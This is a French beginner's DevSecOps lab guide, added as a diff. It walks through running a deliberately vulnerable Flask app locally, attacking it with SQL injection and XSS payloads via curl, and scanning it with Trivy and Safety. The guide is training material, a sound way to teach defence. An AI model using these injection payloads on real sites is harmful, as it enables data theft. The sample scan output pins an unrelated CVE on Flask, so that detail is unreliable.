@@ -1,0 +1,412 @@
+╔═══════════════════════════════════════════════════════════════════╗
+║                                                                   ║
+║     GUIDE COMPLET PAS À PAS - DevSecOps pour Débutants         ║
+║                                                                   ║
+║              Voir le README.md pour plus de détails              ║
+║                                                                   ║
+╚═══════════════════════════════════════════════════════════════════╝
+
+
+════════════════════════════════════════════════════════════════════
+ PHASE 1: VÉRIFIER LES PRÉREQUIS
+════════════════════════════════════════════════════════════════════
+
+1. Ouvrir un terminal (PowerShell ou CMD sur Windows)
+
+2. Vérifier Docker:
+   Command: docker --version
+   Expected: Docker version 20.x.x ou supérieur
+   If ERROR: Téléchargez Docker Desktop
+
+3. Vérifier la connexion Internet:
+   Command: ping 8.8.8.8
+   Expected: Réponse positive (confirmant la connexion)
+
+
+════════════════════════════════════════════════════════════════════
+ PHASE 2: PRÉPARATION DU PROJET
+════════════════════════════════════════════════════════════════════
+
+1. Naviguer vers le dossier DevSecOps:
+   Command: cd C:\Users\Messaoud\Documents\DevSecOps
+
+2. Vérifier l'existence des fichiers:
+   Command: dir
+   Expected: Voir app/, .github/, docker-compose.yml, README.md
+
+3. Vérifier l'arborescence:
+   Command: tree /F
+   (ou ls -R sous Linux/Mac)
+
+
+════════════════════════════════════════════════════════════════════
+ PHASE 3: BUILD DE L'IMAGE DOCKER
+════════════════════════════════════════════════════════════════════
+
+ℹ️  Cette étape crée une image réutilisable de l'application
+
+1. Constructor l'image:
+   Command: docker build -t vulnerable-app:latest ./app
+
+   Cela fera:
+   • Télécharger python:3.9-slim (~130 MB)
+   • Copier app.py et requirements.txt
+   • Installer Flask et requests
+   Durée: 2-5 minutes selon votre connexion
+
+2. Vérifier que l'image est créée:
+   Command: docker images | grep vulnerable-app
+   Expected: IMG vulnerable-app    latest    xxxxxxx    500MB
+
+
+════════════════════════════════════════════════════════════════════
+ PHASE 4: DÉMARRAGE DE L'APPLICATION
+════════════════════════════════════════════════════════════════════
+
+ℹ️  Cette étape lance le conteneur Docker
+
+1. Nettoyer les anciens services (si relance):
+   Command: docker-compose down -v
+
+2. Démarrer les services:
+   Command: docker-compose up -d
+
+   Expected Output:
+   ✓ Creating devsecops-vulnerable-app ... done
+
+3. Attendre 10 secondes que l'app démarre
+
+4. Vérifier que c'est en route:
+   Command: docker ps
+   Expected: devsecops-vulnerable-app    STATUS: Up X seconds
+
+
+════════════════════════════════════════════════════════════════════
+ PHASE 5: TESTER L'APPLICATION - PAGE D'ACCUEIL
+════════════════════════════════════════════════════════════════════
+
+ℹ️  Vérifier que l'app répond sur le port 5000
+
+Option 1: Via Navigateur
+   1. Ouvrir: http://localhost:5000
+   2. Expected: Page titre "Application Vulnérable DevSecOps"
+
+Option 2: Via Terminal
+   Command: curl http://localhost:5000
+   Expected: HTML avec <h1>⚠️ Application Vulnérable DevSecOps</h1>
+
+Option 3: Via Health Check
+   Command: curl http://localhost:5000/health
+   Expected: {"status": "ok"}
+
+
+════════════════════════════════════════════════════════════════════
+ PHASE 6: EXPLOITER L'INJECTION SQL
+════════════════════════════════════════════════════════════════════
+
+🚨 CES VULNÉRABILITÉS EXISTENT VOLONTAIREMENT POUR LA FORMATION!
+
+Étape 1: Recherche Normale (sans injection)
+─────────────────────────────────────────────
+
+Command: curl "http://localhost:5000/search?query=admin"
+
+Expected Result:
+  Affiche 1 résultat:
+  - ID: 1
+  - Username: admin
+  - Password: password123  ← Remarquez le password en CLAIR!
+  - Email: admin@example.com
+
+
+Étape 2: INJECTION SQL Simple
+────────────────────────────────
+
+⚠️ Cette commande injecte du code SQL arbitrary!
+
+Command: curl "http://localhost:5000/search?query=admin' OR '1'='1"
+
+Expected Result:
+  ✓ Affiche TOUS les utilisateurs (admin ET user)!
+  ✓ Voir les deux passwords:
+    - admin / password123
+    - user / user456
+
+Explication:
+  • La query devient: SELECT * FROM users WHERE username LIKE '%admin' OR '1'='1%'
+  • Condition '1'='1' est TOUJOURS vrai
+  • Donc retourne TOUS les users
+
+
+Étape 3: INJECTION SQL Plus Avancée
+───────────────────────────────────
+
+Command: curl "http://localhost:5000/search?query=%' UNION SELECT 1,2,3,4 -- "
+
+Expected Result:
+  Résultats de l'UNION query
+
+
+Étape 4: Voir TOUS les utilisateurs + passwords
+────────────────────────────────────────────────
+
+Command: curl "http://localhost:5000/search?query=%"
+
+Expected Result:
+  ✓ Tous les utilisateurs avec leurs passwords en CLAIR
+
+⚠️ DANGER RÉEL: Avec une vraie base de données, cela permettrait de voler:
+  • Passwords (non hashés = catastrophe)
+  • Email (spam, phishing)
+  • Données sensibles
+
+
+════════════════════════════════════════════════════════════════════
+ PHASE 7: EXPLOITER LE XSS (Cross-Site Scripting)
+════════════════════════════════════════════════════════════════════
+
+🚨 CES VULNÉRABILITÉS EXISTENT VOLONTAIREMENT POUR LA FORMATION!
+
+Étape 1: XSS Simple via Terminal
+─────────────────────────────────
+
+Command (WARNING - Attention au copier-coller):
+  curl "http://localhost:5000/reflect?param=<script>alert('XSS')</script>"
+
+Expected Result:
+  La réponse HTML contient: <script>alert('XSS')</script>
+  
+Why it's dangerous:
+  • Si un utilisateur ouvre ce lien, le JavaScript s'exécute
+  • Peut voler les cookies/tokens de session
+  • Permet le vol de données
+
+
+Étape 2: XSS via Navigateur (meilleure visualisation)
+──────────────────────────────────────────────────────
+
+1. Ouvrir dans le navigateur:
+   http://localhost:5000/reflect?param=<h1>HACKED!</h1>
+
+2. Expected: Voir "HACKED!" en gros
+
+3. Ouvrir les Developer Tools (F12) et vérifier le code source:
+   <p>Votre paramètre: <h1>HACKED!</h1></p>
+
+4. Autre test avec des attributs d'événement:
+   http://localhost:5000/reflect?param=<img src=x onerror="alert('XSS')">
+
+
+═════════════════════════════════════════════════════════════════════
+ PHASE 8: SCANNER AVEC TRIVY (Vulnérabilités Docker)
+═════════════════════════════════════════════════════════════════════
+
+ℹ️  Trivy scanne l'image Docker pour trouver les dépendances vuln.
+
+Étape 1: Installation de Trivy (si pas installé)
+─────────────────────────────────────────────────
+
+Windows (avec Chocolatey):
+  Command: choco install trivy
+
+Windows (sans Chocolatey):
+  • Télécharger depuis: https://github.com/aquasecurity/trivy/releases
+  • Extraire dans un dossier
+  • Ajouter au PATH
+
+Ou utiliser l'image Docker (plus simple):
+  ✓ Aucune installation nécessaire
+
+
+Étape 2: Scanner avec Trivy
+────────────────────────────
+
+Via Docker (recommandé):
+  Command: docker run --rm -v /var/run/docker.sock:/var/run/docker.sock \
+             aquasecurity/trivy image vulnerable-app:latest
+
+Expected Result:
+  ✓ Voir CRITICAL vulnerabilities: 1-2 (e.g., Flask 2.3.0)
+  ✓ Voir HIGH vulnerabilities: 3-5 (e.g., requests 2.28.0)
+  ✓ Voir les CVE details:
+    - Package: Flask
+    - Version: 2.3.0
+    - Severity: CRITICAL
+    - CVE: CVE-2023-46604
+
+
+Étape 3: Rapport détaillé en JSON
+──────────────────────────────────
+
+Command: docker run --rm -v /var/run/docker.sock:/var/run/docker.sock \
+           aquasecurity/trivy image --format json --output report.json \
+           vulnerable-app:latest
+
+Result: report.json est créé avec tous les détails
+
+
+═════════════════════════════════════════════════════════════════════
+ PHASE 9: SCANNER LES DÉPENDANCES (Safety)
+═════════════════════════════════════════════════════════════════════
+
+ℹ️  Safety scanne requirements.txt pour les dépendances vulnérables
+
+Étape 1: Installer Safety
+──────────────────────────
+
+Command: pip install safety
+
+Durée: 10-30 secondes
+
+
+Étape 2: Scanner
+────────────────
+
+Command: cd app && safety check
+
+Expected Result:
+  ✓ Flask==2.3.0 → vulnerability found
+  ✓ requests==2.28.0 → vulnerability found
+  
+Output:
+  ┌────────────────────────────────────────────────┐
+  │ Package  Version  Vulnerability               │
+  ├────────────────────────────────────────────────┤
+  │ flask    2.3.0    CVE-2023-46604 (CRITICAL)  │
+  └────────────────────────────────────────────────┘
+
+
+Étape 3: Rapport JSON
+──────────────────────
+
+Command: safety check --json > safety_report.json
+
+Result: safety_report.json pour analyse
+
+
+═════════════════════════════════════════════════════════════════════
+ PHASE 10: NETTOYER & ARRÊTER
+═════════════════════════════════════════════════════════════════════
+
+Arrêt simple (conteneurs restent):
+  Command: docker-compose stop
+
+Arrêt complet (conteneurs supprimés):
+  Command: docker-compose down
+
+Arrêt complet + suppression des volumes:
+  Command: docker-compose down -v
+
+Voir les logs avant arrêt:
+  Command: docker logs devsecops-vulnerable-app
+
+Vider tout (ATTENTION! À utiliser avec prudence):
+  Command: docker system prune -a
+
+
+═════════════════════════════════════════════════════════════════════
+ RÉSUMÉ DES COMMANDES ESSENTIELLES
+═════════════════════════════════════════════════════════════════════
+
+BUILD ET LANCEMENT:
+  docker build -t vulnerable-app:latest ./app
+  docker-compose up -d
+  curl http://localhost:5000
+
+TESTS DE VULNÉRABILITÉS:
+  curl "http://localhost:5000/search?query=admin' OR '1'='1"
+  curl "http://localhost:5000/reflect?param=<script>alert('XSS')</script>"
+
+SCANS DE SÉCURITÉ:
+  docker run --rm -v /var/run/docker.sock:/var/run/docker.sock aquasecurity/trivy image vulnerable-app:latest
+  pip install safety && cd app && safety check
+
+ARRÊT:
+  docker-compose down -v
+
+LOGS:
+  docker logs devsecops-vulnerable-app
+
+
+═════════════════════════════════════════════════════════════════════
+ DÉPANNAGE - ERREURS COURANTES
+═════════════════════════════════════════════════════════════════════
+
+1. "Cannot find module Flask"
+   → Solution: pip install -r app/requirements.txt
+
+2. "Port 5000 already in use"
+   → Solution: docker-compose down && docker-compose up -d
+
+3. "ERROR: Docker daemon not running"
+   → Solution: Ouvrir Docker Desktop
+
+4. "ERROR: error during connect: Get... connection refused"
+   → Solution: Attendre 10 secondes que le service démarre
+
+5. "Connection refused (localhost:5000)"
+   → Solution: 
+      - Vérifier: docker ps
+      - Vérifier les logs: docker logs devsecops-vulnerable-app
+      - Relancer: docker-compose down -v && docker-compose up -d
+
+
+═════════════════════════════════════════════════════════════════════
+ RÉSULTATS FINAUX ATTENDUS
+═════════════════════════════════════════════════════════════════════
+
+Checklist de validation:
+  ✅ App démarre sur http://localhost:5000
+  ✅ Injection SQL retourne tous les utilisateurs
+  ✅ Injection SQL affiche les passwords
+  ✅ XSS exécute le code JavaScript
+  ✅ Trivy détecte 4-6 vulnérabilités
+  ✅ Safety détecte 1-2 problèmes
+  ✅ docker-compose down nettoie tout
+  ✅ Pas d'erreurs dans les logs
+
+Statistiques:
+  • Vulnérabilités détectées: 5-10 (Trivy + Safety)
+  • Failles applicatives: 2 (SQL Injection + XSS)
+  • Dépendances obsolètes: 2 (Flask, requests)
+  • Temps total de setup: 20-30 minutes
+
+
+═════════════════════════════════════════════════════════════════════
+ PROCHAINES ÉTAPES
+═════════════════════════════════════════════════════════════════════
+
+1. 🔧 Fixer les vulnérabilités:
+   • Utiliser des prepared statements (SQL)
+   • Échapper le HTML (XSS)
+   • Mettre à jour les dépendances
+
+2. 📤 Initialiser Git:
+   git init
+   git add .
+   git commit -m "Initial commit: DevSecOps project"
+
+3. 🚀 Pousser vers GitHub:
+   git remote add origin <votre-repo-url>
+   git push -u origin main
+
+4. 🏗️ Ajouter un SOC:
+   • Lire AJOUTER_SOC_PLUS_TARD.sh
+   • Décommenter docker-compose.yml
+   • Configurer ELK Stack
+
+5. 📊 Monitorer les attaques en temps réel
+   • Accéder à Kibana sur http://localhost:5601
+   • Créer des dashboards
+
+
+═════════════════════════════════════════════════════════════════════
+FIN DU GUIDE
+═════════════════════════════════════════════════════════════════════
+
+Pour toute question, voir:
+  • README.md: Guide général
+  • COMMANDES_COMPLET.ps1: Version détaillée
+  • Les commentaires dans les fichiers .py (en français)
+
+Bonne chance! 🎓
